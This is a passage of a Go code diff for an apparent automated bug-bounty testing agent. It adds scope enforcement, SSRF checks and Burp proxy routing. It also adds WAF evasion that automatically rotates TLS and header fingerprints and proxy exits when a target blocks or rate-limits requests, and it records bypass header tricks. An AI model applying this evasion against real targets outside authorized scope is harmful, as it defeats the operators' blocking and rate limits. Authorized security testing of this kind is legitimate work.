@@ -4,12 +4,14 @@ import (
 	"bytes"
 	"context"
 	"crypto/tls"
+	"encoding/base64"
 	"encoding/json"
 	"fmt"
 	"go/ast"
 	"go/parser"
 	"go/token"
 	"io"
+	"mime/multipart"
 	"net"
 	"net/http"
 	"net/url"
@@ -22,10 +24,13 @@ import (
 	"strconv"
 	"strings"
 	"sync"
-	"syscall"
 	"time"
 
+	"github.com/Autumn-27/artex/db"
+	"github.com/Autumn-27/artex/guard"
 	"github.com/Autumn-27/artex/hosttools"
+	"github.com/Autumn-27/artex/opsec"
+	"github.com/Autumn-27/artex/payload"
 	"github.com/Autumn-27/artex/resource"
 	"github.com/Autumn-27/artex/sandbox"
 	actool "github.com/Autumn-27/norma/tool"
@@ -33,6 +38,34 @@ import (
 
 func boolp(desc string) map[string]any {
 	return map[string]any{"type": "boolean", "description": desc}
+}
+
+var (
+	egressRotateHookMu sync.RWMutex
+	egressRotateHook   func(taskID int64, targetHost, reason string) bool
+)
+
+// SetEgressRotateHook registers the server callback invoked automatically when consecutive
+// target-specific WAF/429/fingerprint blocks hit to switch Mihomo/proxy exits immediately.
+func SetEgressRotateHook(fn func(taskID int64, targetHost, reason string) bool) {
+	egressRotateHookMu.Lock()
+	egressRotateHook = fn
+	egressRotateHookMu.Unlock()
+}
+
+func triggerEgressRotate(taskID int64, targetHost, reason string) bool {
+	egressRotateHookMu.RLock()
+	fn := egressRotateHook
+	egressRotateHookMu.RUnlock()
+	if fn == nil {
+		return false
+	}
+	return fn(taskID, targetHost, reason)
+}
+
+// RotateTargetHTTPProfile advances the coherent Header+TLS fingerprint profile for (taskID, host).
+func RotateTargetHTTPProfile(taskID int64, targetHost string) string {
+	return opsec.RotateTargetProfile(taskID, targetHost).ID
 }
 
 func toolError(msg string) actool.Result {
@@ -65,16 +98,41 @@ type persistedSessionData struct {
 	Headers map[string]string         `json:"headers"`
 }
 
-func sessionMapKey(taskID int64, sessionName string) string {
+func sessionMapKey(taskID int64, sessionName, proxyURL string) string {
 	if sessionName == "" {
 		sessionName = "default"
+	}
+	if proxyURL != "" {
+		return fmt.Sprintf("t%d:%s@%s", taskID, sessionName, proxyURL)
 	}
 	return fmt.Sprintf("t%d:%s", taskID, sessionName)
 }
 
+func resolveSessionProxyURL(routeThroughBurp *bool) string {
+	if routeThroughBurp != nil {
+		if !*routeThroughBurp {
+			return ""
+		}
+		return defaultBurpProxyURL()
+	}
+	if v := strings.TrimSpace(os.Getenv("BURP_PROXY_URL")); v != "" {
+		return v
+	}
+	if host := strings.TrimSpace(os.Getenv("BURP_HOST")); host != "" {
+		return "http://" + host + ":8080"
+	}
+	return ""
+}
+
 func getTaskSessionDir(taskID int64) string {
-	dir := filepath.Join(os.TempDir(), "artex_sessions", fmt.Sprintf("task_%d", taskID))
-	_ = os.MkdirAll(dir, 0o755)
+	base := strings.TrimSpace(os.Getenv("ARTEX_WORK_DIR"))
+	if base != "" {
+		dir := filepath.Join(base, "tasks", fmt.Sprintf("task_%d", taskID), ".sessions")
+		_ = os.MkdirAll(dir, 0o700)
+		return dir
+	}
+	dir := filepath.Join(os.TempDir(), fmt.Sprintf("artex_sessions_%d", os.Getuid()), fmt.Sprintf("task_%d", taskID))
+	_ = os.MkdirAll(dir, 0o700)
 	return dir
 }
 
@@ -131,7 +189,7 @@ func loadPersistedTaskSession(taskID int64, sessionName string, state *sessionSt
 	}
 }
 
-// CleanupTaskSessions removes all in-memory HTTP session jars belonging to taskID.
+// CleanupTaskSessions removes all in-memory and on-disk HTTP session jars belonging to taskID.
 func CleanupTaskSessions(taskID int64) {
 	if taskID <= 0 {
 		return
@@ -144,6 +202,7 @@ func CleanupTaskSessions(taskID int64) {
 		}
 	}
 	sessionJarsLock.Unlock()
+	_ = os.RemoveAll(getTaskSessionDir(taskID))
 }
 
 func getSessionClient(sessionName string, timeout time.Duration) *sessionState {
@@ -151,47 +210,121 @@ func getSessionClient(sessionName string, timeout time.Duration) *sessionState {
 }
 
 func getTaskSessionClient(taskID int64, sessionName string, timeout time.Duration) *sessionState {
+	return getTaskSessionClientWithProxy(taskID, sessionName, timeout, "")
+}
+
+func getTaskSessionClientWithProxy(taskID int64, sessionName string, timeout time.Duration, proxyURL string) *sessionState {
+	return getTaskSessionClientForRun(taskID, "", sessionName, timeout, proxyURL)
+}
+
+// buildTaskSessionTransport builds an HTTP transport with RoE dial-time enforcement
+// and optional Burp proxy routing, failing closed whenever dialer setup errors.
+func buildTaskSessionTransport(taskID int64, proxyURL string) *http.Transport {
+	dialer, parsedProxy, _, err := newScopeControlledDialer(taskID, 10*time.Second, proxyURL)
+	if err != nil || dialer == nil {
+		return &http.Transport{
+			TLSClientConfig: &tls.Config{MinVersion: tls.VersionTLS12},
+			DialContext: func(context.Context, string, string) (net.Conn, error) {
+				if err != nil {
+					return nil, fmt.Errorf("RoE dialer unavailable (fail-closed): %w", err)
+				}
+				return nil, fmt.Errorf("RoE dialer unavailable (fail-closed)")
+			},
+		}
+	}
+
+	proxyFunc := http.ProxyFromEnvironment
+	if parsedProxy != nil {
+		proxyFunc = http.ProxyURL(parsedProxy)
+	}
+
+	return &http.Transport{
+		TLSClientConfig:     &tls.Config{InsecureSkipVerify: true},
+		Proxy:               proxyFunc,
+		DialContext:         dialer.DialContext,
+		ForceAttemptHTTP2:   true,
+		MaxIdleConns:        100,
+		IdleConnTimeout:     90 * time.Second,
+		TLSHandshakeTimeout: 10 * time.Second,
+	}
+}
+
+// UpdateTaskSessionAuth updates headers (e.g. refreshed Bearer / X-CSRF-Token) and cookies on a live task session jar.
+func UpdateTaskSessionAuth(taskID int64, sessionName string, hdrs map[string]string, cookies []*http.Cookie) {
+	if taskID <= 0 {
+		return
+	}
+	state := getTaskSessionClientForRun(taskID, "", sessionName, 20*time.Second, "")
+	state.mu.Lock()
+	defer state.mu.Unlock()
+	if state.headers == nil {
+		state.headers = make(map[string]string)
+	}
+	for k, v := range hdrs {
+		if strings.TrimSpace(k) != "" && strings.TrimSpace(v) != "" {
+			state.headers[k] = v
+		}
+	}
+	if len(cookies) > 0 {
+		if state.cookies == nil {
+			state.cookies = make(map[string][]*http.Cookie)
+		}
+		state.cookies["_refreshed"] = cookies
+	}
+}
+
+// GetTaskSessionAuthSnapshot returns a copy of headers and refreshed cookies cached for a task session.
+func GetTaskSessionAuthSnapshot(taskID int64, sessionName string) (map[string]string, []*http.Cookie) {
+	if taskID <= 0 {
+		return nil, nil
+	}
+	state := getTaskSessionClientForRun(taskID, "", sessionName, 20*time.Second, "")
+	state.mu.Lock()
+	defer state.mu.Unlock()
+	hdrs := make(map[string]string, len(state.headers))
+	for k, v := range state.headers {
+		hdrs[k] = v
+	}
+	var cks []*http.Cookie
+	for _, list := range state.cookies {
+		cks = append(cks, list...)
+	}
+	return hdrs, cks
+}
+
+func getTaskSessionClientForRun(taskID int64, runDir, sessionName string, timeout time.Duration, proxyURL string) *sessionState {
+	proxyURL = strings.TrimSpace(proxyURL)
+
 	sessionJarsLock.Lock()
 	defer sessionJarsLock.Unlock()
 
-	key := sessionMapKey(taskID, sessionName)
+	key := sessionMapKey(taskID, sessionName, proxyURL)
 	if state, ok := sessionJars[key]; ok {
 		return state
 	}
 
-	dialer := &net.Dialer{
-		Timeout:   10 * time.Second,
-		KeepAlive: 30 * time.Second,
-		Control: func(network, address string, c syscall.RawConn) error {
-			host, _, err := net.SplitHostPort(address)
-			if err != nil {
-				host = address
+	client := &http.Client{
+		Transport: buildTaskSessionTransport(taskID, proxyURL),
+		Jar:       newJarStore(sharedTaskJarPath(taskID, runDir, sessionName)),
+		Timeout:   timeout,
+		CheckRedirect: func(req *http.Request, via []*http.Request) error {
+			if len(via) >= 10 {
+				return fmt.Errorf("stopped after 10 redirects")
 			}
-			ip := net.ParseIP(host)
-			if ip != nil {
-				gov := getOrInitTaskBountyGovernor(taskID)
-				if gov != nil {
-					if err := gov.CheckIPScope(ip); err != nil {
-						return fmt.Errorf("dial-time RoE violation: %w", err)
+			if req != nil && req.URL != nil {
+				if gov := getOrInitTaskBountyGovernor(taskID); gov != nil {
+					if ok, reason := gov.ValidateTarget(req.URL.String()); !ok {
+						return fmt.Errorf("redirect scope violation: %s", reason)
+					}
+				}
+				if proxyURL != "" {
+					if err := verifyProxiedTargetIPs(req.Context(), taskID, req.URL.String()); err != nil {
+						return fmt.Errorf("redirect proxy SSRF violation: %w", err)
 					}
 				}
 			}
 			return nil
 		},
-	}
-
-	transport := &http.Transport{
-		TLSClientConfig:     &tls.Config{InsecureSkipVerify: true},
-		Proxy:               http.ProxyFromEnvironment,
-		DialContext:         dialer.DialContext,
-		MaxIdleConns:        100,
-		IdleConnTimeout:     90 * time.Second,
-		TLSHandshakeTimeout: 10 * time.Second,
-	}
-
-	client := &http.Client{
-		Transport: transport,
-		Timeout:   timeout,
 	}
 
 	state := &sessionState{
@@ -207,7 +340,129 @@ func getTaskSessionClient(taskID int64, sessionName string, timeout time.Duratio
 	return state
 }
 
-// checkTaskScope enforces that targetURL belongs to the authorized task_scope, company_scope, or bounty RoE policy.
+// proxyLookupIPFn allows offline tests to inject deterministic DNS resolution for pre-proxy SSRF validation.
+var proxyLookupIPFn = func(ctx context.Context, host string) ([]net.IPAddr, error) {
+	return net.DefaultResolver.LookupIPAddr(ctx, host)
+}
+
+// verifyProxiedTargetIPs resolves destination hostnames before forwarding over Burp Proxy
+// so RFC1918/metadata SSRF protections remain active even when TCP connects go to Burp.
+func verifyProxiedTargetIPs(ctx context.Context, taskID int64, rawURL string) error {
+	gov := getOrInitTaskBountyGovernor(taskID)
+	if gov == nil {
+		return nil
+	}
+	u, err := url.Parse(rawURL)
+	if err != nil {
+		return err
+	}
+	host := strings.ToLower(stripHostPort(u.Host))
+	if host == "" {
+		return nil
+	}
+	if ip := guard.NormalizeIP(host); ip != nil {
+		return gov.CheckIPScope(ip)
+	}
+	if ip := net.ParseIP(host); ip != nil {
+		return gov.CheckIPScope(ip)
+	}
+	rCtx, cancel := context.WithTimeout(ctx, 2*time.Second)
+	defer cancel()
+	addrs, lookupErr := proxyLookupIPFn(rCtx, host)
+	if lookupErr != nil || len(addrs) == 0 {
+		if gov.StrictDNSEnabled() {
+			return fmt.Errorf("pre-proxy strict DNS resolution failed for %s: %v", host, lookupErr)
+		}
+		return nil
+	}
+	for _, a := range addrs {
+		if err := gov.CheckIPScope(a.IP); err != nil {
+			return fmt.Errorf("pre-proxy DNS RoE violation: %w", err)
+		}
+	}
+	return nil
+}
+
+func prepareSessionHTTPRequest(req *http.Request, state *sessionState, extraHeaders map[string]string, persist bool) {
+	if req == nil || state == nil {
+		return
+	}
+	u := req.URL
+	state.mu.Lock()
+	for k, v := range state.headers {
+		req.Header.Set(k, v)
+	}
+	for k, v := range extraHeaders {
+		req.Header.Set(k, v)
+		if persist {
+			state.headers[k] = v
+		}
+	}
+	if u != nil {
+		if cookies, ok := state.cookies[u.Host]; ok {
+			for _, c := range cookies {
+				req.AddCookie(c)
+			}
+		}
+	}
+	state.mu.Unlock()
+}
+
+// readBoundedHTTPBody reads normal responses up to maxBytes and captures initial
+// Server-Sent Events (text/event-stream) chunks cleanly without blocking until EOF.
+func readBoundedHTTPBody(resp *http.Response, maxBytes int64, sseWait time.Duration) ([]byte, bool, error) {
+	if resp == nil || resp.Body == nil {
+		return nil, false, nil
+	}
+	ctype := strings.ToLower(resp.Header.Get("Content-Type"))
+	if !strings.Contains(ctype, "text/event-stream") {
+		b, err := io.ReadAll(io.LimitReader(resp.Body, maxBytes))
+		return b, false, err
+	}
+	type chunkRes struct {
+		data []byte
+		err  error
+	}
+	ch := make(chan chunkRes, 1)
+	go func() {
+		buf := make([]byte, min(int(maxBytes), 16384))
+		var out []byte
+		for int64(len(out)) < maxBytes {
+			n, err := resp.Body.Read(buf)
+			if n > 0 {
+				out = append(out, buf[:n]...)
+				if bytes.Contains(out, []byte("\n\n")) || bytes.Contains(out, []byte("\r\n\r\n")) {
+					break
+				}
+			}
+			if err != nil {
+				ch <- chunkRes{data: out, err: err}
+				return
+			}
+		}
+		ch <- chunkRes{data: out}
+	}()
+	timer := time.NewTimer(sseWait)
+	defer timer.Stop()
+	select {
+	case r := <-ch:
+		if r.err != nil && r.err != io.EOF && len(r.data) == 0 {
+			return nil, true, r.err
+		}
+		return r.data, true, nil
+	case <-timer.C:
+		_ = resp.Body.Close()
+		select {
+		case r := <-ch:
+			return r.data, true, nil
+		default:
+			return nil, true, nil
+		}
+	}
+}
+
+// checkTaskScope enforces that targetURL belongs to the authorized task_scope, company_scope,
+// global/task asset_intercept block/allowlist gates, or bounty RoE policy.
 func (t *ToolSet) checkTaskScope(targetURL string) (bool, string) {
 	// 1. Bug Bounty Scope Governor enforcement (in-scope / out-of-scope / private IP / rate limit)
 	gov := getOrInitTaskBountyGovernor(t.taskID)
@@ -215,10 +470,6 @@ func (t *ToolSet) checkTaskScope(targetURL string) (bool, string) {
 		if allowed, reason := gov.ValidateTarget(targetURL); !allowed {
 			return false, fmt.Sprintf("Bounty RoE 拦截: %s", reason)
 		}
-	}
-
-	if t.as == nil || t.taskID <= 0 {
-		return true, "" // Unconstrained or standalone testing
 	}
 
 	u, err := url.Parse(targetURL)
@@ -230,14 +481,48 @@ func (t *ToolSet) checkTaskScope(targetURL string) (bool, string) {
 	if targetHost == "" {
 		return false, "目标主机名为空"
 	}
+	if t.programProfile != nil {
+		if ex := checkProgramExcluded(targetURL, t.programProfile.Excluded); ex != "" {
+			return false, fmt.Sprintf("目标命中 Program Profile excluded 规则 (%s)", ex)
+		}
+	}
+	targetIP := guard.NormalizeIP(targetHost)
+	if targetIP == nil {
+		targetIP = net.ParseIP(targetHost)
+	}
 
-	// 优先查询任务作用域
+	// 2. Enforce global and per-task Asset Intercept block/allowlist rules even on direct URL calls
+	if t.as != nil {
+		blockRules, _ := t.as.ListAssetInterceptRules()
+		var allowRules []db.AssetInterceptRule
+		if t.taskID > 0 {
+			if tb, ta, terr := t.as.TaskInterceptRulesSplit(t.taskID); terr == nil {
+				blockRules = append(blockRules, tb...)
+				allowRules = ta
+			}
+		}
+		if len(blockRules) > 0 || len(allowRules) > 0 {
+			var domains, ips []string
+			if targetIP != nil {
+				ips = []string{targetHost}
+			} else {
+				domains = []string{targetHost}
+			}
+			if dec := db.EvaluateAssetGate(blockRules, allowRules, domains, ips, []string{targetURL}); !dec.Allowed {
+				return false, fmt.Sprintf("资产拦截规则阻断: %s", dec.Reason)
+			}
+		}
+	}
+
+	if t.as == nil || t.taskID <= 0 {
+		return true, "" // Unconstrained or standalone testing
+	}
+
+	// 3. Enforce explicit task_scope (when configured on the task)
 	scopes, err := t.as.ListTaskScope(t.taskID)
 	if err != nil || len(scopes) == 0 {
 		return true, ""
 	}
-
-	targetIP := net.ParseIP(targetHost)
 
 	for _, s := range scopes {
 		val := strings.ToLower(strings.TrimSpace(s.Value))
@@ -271,6 +556,41 @@ func (t *ToolSet) checkTaskScope(targetURL string) (bool, string) {
 	return false, fmt.Sprintf("目标主机 %s 不在当前任务授权测试范围 (task_scope) 内，已阻止越界请求", targetHost)
 }
 
+// authorizeWebTarget runs checkTaskScope AND applies BountyScopeGovernor rate limiting.
+func (t *ToolSet) authorizeWebTarget(ctx context.Context, targetURL string) (bool, string) {
+	if allowed, reason := t.checkTaskScope(targetURL); !allowed {
+		return false, reason
+	}
+	if gov := getOrInitTaskBountyGovernor(t.taskID); gov != nil {
+		if err := gov.WaitRateLimit(ctx); err != nil {
+			return false, fmt.Sprintf("Bounty RoE 速率控制中断: %v", err)
+		}
+	}
+	return true, ""
+}
+
+// buildTargetURLFromHost constructs an HTTP/HTTPS URL for scope checking raw host/port/request inputs.
+func buildTargetURLFromHost(host string, port int, useHTTPS bool, rawPath string) string {
+	scheme := "http"
+	if useHTTPS {
+		scheme = "https"
+	}
+	host = strings.TrimSpace(host)
+	path := strings.TrimSpace(rawPath)
+	if path == "" {
+		path = "/"
+	} else if !strings.HasPrefix(path, "/") && !strings.HasPrefix(path, "http") {
+		path = "/" + path
+	}
+	if strings.HasPrefix(path, "http://") || strings.HasPrefix(path, "https://") {
+		return path
+	}
+	if port > 0 && !strings.Contains(host, ":") {
+		return fmt.Sprintf("%s://%s:%d%s", scheme, host, port, path)
+	}
+	return fmt.Sprintf("%s://%s%s", scheme, host, path)
+}
+
 func stripHostPort(hostport string) string {
 	h, _, err := net.SplitHostPort(hostport)
 	if err != nil {
@@ -291,23 +611,25 @@ func (t *ToolSet) httpRequest() actool.CoreTool {
 			"内置授权范围守卫：自动校验 URL 是否在当前任务 scope 内，防止越界探测。\n"+
 			"返回：状态码、响应头、正文（截短预览+长度）、耗时、重定向追踪及提取的 Set-Cookie。",
 		obj(map[string]any{
-			"url":              str("目标完整 URL（例：http://target.com/api/v1/auth/login）"),
-			"method":           str("HTTP 方法：GET|POST|PUT|DELETE|PATCH|OPTIONS|HEAD（默认 GET）"),
-			"headers":          map[string]any{"type": "object", "description": "自定义请求头键值对（例：{\"Authorization\": \"Bearer xxx\", \"Content-Type\": \"application/json\"}）"},
-			"body":             str("请求体正文（文本、JSON 或 raw payload；GET/HEAD 时忽略）"),
-			"session":          str("会话名称（用于保持和复用 Cookies 与会话状态，缺省为 default）"),
-			"timeout_sec":      intp("请求超时时间（秒，默认 15）"),
-			"follow_redirects": boolp("是否自动跟踪 301/302 重定向（默认 true）"),
+			"url":                str("目标完整 URL（例：http://target.com/api/v1/auth/login）"),
+			"method":             str("HTTP 方法：GET|POST|PUT|DELETE|PATCH|OPTIONS|HEAD（默认 GET）"),
+			"headers":            map[string]any{"type": "object", "description": "自定义请求头键值对（例：{\"Authorization\": \"Bearer xxx\", \"Content-Type\": \"application/json\"}）"},
+			"body":               str("请求体正文（文本、JSON 或 raw payload；GET/HEAD 时忽略）"),
+			"session":            str("会话名称（用于保持和复用 Cookies 与会话状态，缺省为 default）"),
+			"timeout_sec":        intp("请求超时时间（秒，默认 15）"),
+			"follow_redirects":   boolp("是否自动跟踪 301/302 重定向（默认 true）"),
+			"route_through_burp": boolp("是否通过 Burp Suite Pro Proxy (:8080) 转发以沉淀代理历史与被动扫描（当配置了 BURP_PROXY_URL/BURP_HOST 时默认 true）"),
 		}, "url"),
-		func(_ context.Context, in json.RawMessage) (actool.Result, error) {
+		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
 			var args struct {
-				URL             string            `json:"url"`
-				Method          string            `json:"method"`
-				Headers         map[string]string `json:"headers"`
-				Body            string            `json:"body"`
-				Session         string            `json:"session"`
-				TimeoutSec      int               `json:"timeout_sec"`
-				FollowRedirects *bool             `json:"follow_redirects"`
+				URL              string            `json:"url"`
+				Method           string            `json:"method"`
+				Headers          map[string]string `json:"headers"`
+				Body             string            `json:"body"`
+				Session          string            `json:"session"`
+				TimeoutSec       int               `json:"timeout_sec"`
+				FollowRedirects  *bool             `json:"follow_redirects"`
+				RouteThroughBurp *bool             `json:"route_through_burp"`
 			}
 			if err := json.Unmarshal(in, &args); err != nil {
 				return toolErrorf("参数解析失败: %v", err), nil
@@ -321,21 +643,28 @@ func (t *ToolSet) httpRequest() actool.CoreTool {
 				rawURL = "http://" + rawURL
 			}
 
-			if allowed, reason := t.checkTaskScope(rawURL); !allowed {
-				return toolError("【范围安全拦截】" + reason), nil
-			}
-
 			method := strings.ToUpper(strings.TrimSpace(args.Method))
 			if method == "" {
 				method = "GET"
 			}
+			releaseSlot, pErr := t.preflightProgramHTTP(ctx, method, rawURL)
+			if pErr != nil {
+				return toolError("【范围安全拦截】" + pErr.Error()), nil
+			}
+			defer releaseSlot()
 
 			timeout := 15 * time.Second
 			if args.TimeoutSec > 0 {
 				timeout = time.Duration(args.TimeoutSec) * time.Second
 			}
 
-			state := getTaskSessionClient(t.taskID, args.Session, timeout)
+			proxyURL := resolveSessionProxyURL(args.RouteThroughBurp)
+			if proxyURL != "" {
+				if err := verifyProxiedTargetIPs(ctx, t.taskID, rawURL); err != nil {
+					return toolError("【代理目标 SSRF 拦截】" + err.Error()), nil
+				}
+			}
+			state := getTaskSessionClientForRun(t.taskID, t.runDir, args.Session, timeout, proxyURL)
 
 			var reqBody io.Reader
 			if len(args.Body) > 0 && method != "GET" && method != "HEAD" {
@@ -348,23 +677,27 @@ func (t *ToolSet) httpRequest() actool.CoreTool {
 			}
 
 			u, _ := url.Parse(rawURL)
-			state.mu.Lock()
-			for k, v := range state.headers {
-				req.Header.Set(k, v)
-			}
-			for k, v := range args.Headers {
-				req.Header.Set(k, v)
-				state.headers[k] = v
-			}
-			if u != nil {
-				if cookies, ok := state.cookies[u.Host]; ok {
-					for _, c := range cookies {
-						req.AddCookie(c)
-					}
+			reqHost := extractHostFromRawURL(rawURL)
+			prof := opsec.ActiveProfileForTarget(t.taskID, reqHost)
+			for hk, hvals := range opsec.BrowserHeadersForProfile(prof) {
+				if req.Header.Get(hk) == "" && len(hvals) > 0 {
+					req.Header.Set(hk, hvals[0])
 				}
 			}
+			prepareSessionHTTPRequest(req, state, args.Headers, true)
+			if t.programHandle != "" && req.Header.Get("X-Bug-Bounty") == "" {
+				req.Header.Set("X-Bug-Bounty", t.programHandle)
+			}
+			state.mu.Lock()
 			reqClient := *state.client
 			state.mu.Unlock()
+			if prof.ID != "" {
+				if baseTr, ok := reqClient.Transport.(*http.Transport); ok && baseTr != nil {
+					clonedTr := baseTr.Clone()
+					clonedTr.TLSClientConfig = opsec.TLSConfigForProfile(prof, true)
+					reqClient.Transport = clonedTr
+				}
+			}
 			reqClient.Timeout = timeout
 
 			if args.FollowRedirects != nil && !*args.FollowRedirects {
@@ -372,7 +705,7 @@ func (t *ToolSet) httpRequest() actool.CoreTool {
 					return http.ErrUseLastResponse
 				}
 			} else {
-				reqClient.CheckRedirect = nil
+				reqClient.CheckRedirect = t.buildScopedRedirectCheck(ctx, proxyURL)
 			}
 
 			start := time.Now()
@@ -392,7 +725,7 @@ func (t *ToolSet) httpRequest() actool.CoreTool {
 				}
 			}
 
-			bodyBytes, err := io.ReadAll(io.LimitReader(resp.Body, 512*1024))
+			bodyBytes, isSSE, err := readBoundedHTTPBody(resp, 512*1024, 2*time.Second)
 			if err != nil {
 				return toolErrorf("读取响应失败: %v", err), nil
 			}
@@ -409,17 +742,91 @@ func (t *ToolSet) httpRequest() actool.CoreTool {
 				truncated = true
 			}
 
-			return jsonResult(map[string]any{
-				"status_code":     resp.StatusCode,
-				"status":          resp.Status,
-				"proto":           resp.Proto,
-				"elapsed_ms":      elapsed,
-				"effective_url":   resp.Request.URL.String(),
-				"response_length": len(bodyBytes),
-				"truncated":       truncated,
-				"headers":         respHeaders,
-				"body":            bodyPreview,
-			})
+			outRes := map[string]any{
+				"status_code":          resp.StatusCode,
+				"status":               resp.Status,
+				"proto":                resp.Proto,
+				"elapsed_ms":           elapsed,
+				"effective_url":        resp.Request.URL.String(),
+				"session_jar":          sharedTaskJarPath(t.taskID, t.runDir, args.Session),
+				"proxied_through_burp": proxyURL != "",
+				"is_sse":               isSSE,
+				"response_length":      len(bodyBytes),
+				"truncated":            truncated,
+				"headers":              respHeaders,
+				"body":                 bodyPreview,
+			}
+			if t.taskID > 0 {
+				tb := GetTaskBlackboard(t.taskID)
+				reqHost := extractHostFromRawURL(rawURL)
+				prof := opsec.ActiveProfileForTarget(t.taskID, reqHost)
+				epPath := "/"
+				if u != nil && u.Path != "" {
+					epPath = u.Path
+				}
+				ctSent := ""
+				hdrTrick := ""
+				for hk, hv := range args.Headers {
+					lhk := strings.ToLower(strings.TrimSpace(hk))
+					if lhk == "content-type" {
+						ctSent = strings.TrimSpace(hv)
+					} else if lhk == "x-original-url" || lhk == "x-rewrite-url" || lhk == "x-forwarded-for" || lhk == "x-http-method-override" || lhk == "x-custom-ip-authorization" {
+						hdrTrick = hk + ": " + hv
+					}
+				}
+				if resp.StatusCode == 400 || resp.StatusCode == 401 || resp.StatusCode == 403 || resp.StatusCode == 406 || resp.StatusCode == 415 || resp.StatusCode == 422 || resp.StatusCode == 429 || resp.StatusCode >= 500 {
+					fc := ClassifyFailure(resp.StatusCode, respHeaders, bodyPreview)
+					if fc.Class != FailNone {
+						outRes["block_classification"] = fc
+						tb.RecordFailure(fc)
+						tb.RecordAttemptOutcome(AttemptOutcome{
+							Host:            reqHost,
+							WAFVendor:       fc.WAFVendor,
+							EndpointPattern: epPath,
+							ToolName:        "http_request",
+							Class:           fc.Class,
+							Success:         false,
+							Technique:       method + " " + ctSent + " " + hdrTrick,
+							ContentType:     ctSent,
+							HeaderTrick:     hdrTrick,
+							ProxyNode:       proxyURL,
+							IdentityProfile: prof.ID,
+							ElapsedMs:       elapsed,
+							Directive:       fc.Directive,
+							ErrorSample:     bodyPreview,
+						})
+						sumAfter := tb.QueryHostIntelligence(reqHost, epPath)
+						if fc.Class == FailFingerprintBlock || strings.Contains(strings.ToLower(fc.WAFVendor), "cloudflare") || strings.Contains(strings.ToLower(fc.WAFVendor), "akamai") || strings.Contains(strings.ToLower(fc.WAFVendor), "imperva") {
+							nextProf := opsec.RotateTargetProfile(t.taskID, reqHost)
+							outRes["rotated_identity_profile"] = nextProf.ID
+						}
+						if (fc.Class == FailWAFBlock || fc.Class == FailRateLimited || fc.Class == FailFingerprintBlock) && sumAfter.ConsecutiveBlocks >= 2 {
+							if triggerEgressRotate(t.taskID, reqHost, string(fc.Class)) {
+								outRes["egress_rotated"] = true
+							}
+						}
+					}
+				} else if resp.StatusCode >= 200 && resp.StatusCode < 300 {
+					sum := tb.QueryHostIntelligence(reqHost, epPath)
+					if sum.ConsecutiveBlocks > 0 || sum.KnownWAF != "" || ctSent != "" || hdrTrick != "" || proxyURL != "" {
+						tb.RecordAttemptOutcome(AttemptOutcome{
+							Host:            reqHost,
+							WAFVendor:       sum.KnownWAF,
+							EndpointPattern: epPath,
+							ToolName:        "http_request",
+							Class:           FailWAFBlock,
+							Success:         true,
+							Technique:       method + " " + ctSent + " " + hdrTrick,
+							ContentType:     ctSent,
+							HeaderTrick:     hdrTrick,
+							ProxyNode:       proxyURL,
+							IdentityProfile: prof.ID,
+							ElapsedMs:       elapsed,
+						})
+					}
+				}
+			}
+			return jsonResult(outRes)
 		},
 	)
 }
@@ -715,11 +1122,13 @@ func (t *ToolSet) apiContract() actool.CoreTool {
 			"支持通过 URL 抓取或直接传入 JSON 文本解析，输出结构化端点清单供快速覆盖与注入探测。",
 		obj(map[string]any{
 			"url":           str("Swagger/OpenAPI 文档地址（如 http://target.com/swagger/v1/swagger.json）"),
+			"base_url":      str("可选：用于将相对 API 路径解析为完整 URL 并写入资产/模糊测试队列的基础地址"),
 			"contract_json": str("直接传入 OpenAPI/Swagger/GraphQL 的 JSON 格式文本"),
 		}),
-		func(_ context.Context, in json.RawMessage) (actool.Result, error) {
+		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
 			var args struct {
 				URL          string `json:"url"`
+				BaseURL      string `json:"base_url"`
 				ContractJSON string `json:"contract_json"`
 			}
 			if err := json.Unmarshal(in, &args); err != nil {
@@ -728,16 +1137,30 @@ func (t *ToolSet) apiContract() actool.CoreTool {
 
 			content := strings.TrimSpace(args.ContractJSON)
 			if content == "" && args.URL != "" {
-				if allowed, reason := t.checkTaskScope(args.URL); !allowed {
+				targetURL := strings.TrimSpace(args.URL)
+				if !strings.HasPrefix(targetURL, "http://") && !strings.HasPrefix(targetURL, "https://") {
+					targetURL = "http://" + targetURL
+				}
+				if allowed, reason := t.authorizeWebTarget(ctx, targetURL); !allowed {
 					return toolError("【范围安全拦截】" + reason), nil
 				}
-				client := &http.Client{Timeout: 10 * time.Second}
-				resp, err := client.Get(args.URL)
+				if err := verifyProxiedTargetIPs(ctx, t.taskID, targetURL); err != nil {
+					return toolError("【SSRF/范围安全拦截】" + err.Error()), nil
+				}
+				client, cerr := t.buildHTTPClient(nil, true, false, 15*time.Second)
+				if cerr != nil {
+					return toolErrorf("构建安全 HTTP 客户端失败: %v", cerr), nil
+				}
+				req, rerr := http.NewRequestWithContext(ctx, http.MethodGet, targetURL, nil)
+				if rerr != nil {
+					return toolErrorf("构建契约请求失败: %v", rerr), nil
+				}
+				resp, err := client.Do(req)
 				if err != nil {
 					return toolErrorf("抓取契约失败: %v", err), nil
 				}
 				defer resp.Body.Close()
-				b, _ := io.ReadAll(io.LimitReader(resp.Body, 2*1024*1024))
+				b, _ := io.ReadAll(io.LimitReader(resp.Body, 4*1024*1024))
 				content = string(b)
 			}
 
@@ -747,14 +1170,154 @@ func (t *ToolSet) apiContract() actool.CoreTool {
 
 			var root map[string]any
 			if err := json.Unmarshal([]byte(content), &root); err != nil {
-				return toolErrorf("契约 JSON 解析失败: %v", err), nil
+				// Non-JSON input: try Python ingest parser (YAML OpenAPI / WSDL SOAP / .proto)
+				ingestScript := resolveSkillScript("skills", "api-fuzz-brain", "scripts", "api_surface_ingest.py")
+				tmpSpec, terr := os.CreateTemp("", "artex_contract_*")
+				if terr == nil {
+					_, _ = tmpSpec.WriteString(content)
+					_ = tmpSpec.Close()
+					defer os.Remove(tmpSpec.Name())
+					if outB, perr := runPythonTool(ctx, filepath.Dir(tmpSpec.Name()), []string{ingestScript, "--contract-file", tmpSpec.Name(), "--base-url", args.BaseURL}, nil); perr == nil {
+						var surf struct {
+							BaseURL   string `json:"base_url"`
+							Endpoints []struct {
+								Path         string           `json:"path"`
+								Method       string           `json:"method"`
+								Summary      string           `json:"summary"`
+								AuthRequired bool             `json:"auth_required"`
+								ContentType  string           `json:"content_type"`
+								Parameters   []map[string]any `json:"parameters"`
+							} `json:"endpoints"`
+						}
+						if json.Unmarshal(outB, &surf) == nil && len(surf.Endpoints) > 0 {
+							bURL := strings.TrimSpace(args.BaseURL)
+							if bURL == "" {
+								bURL = surf.BaseURL
+							}
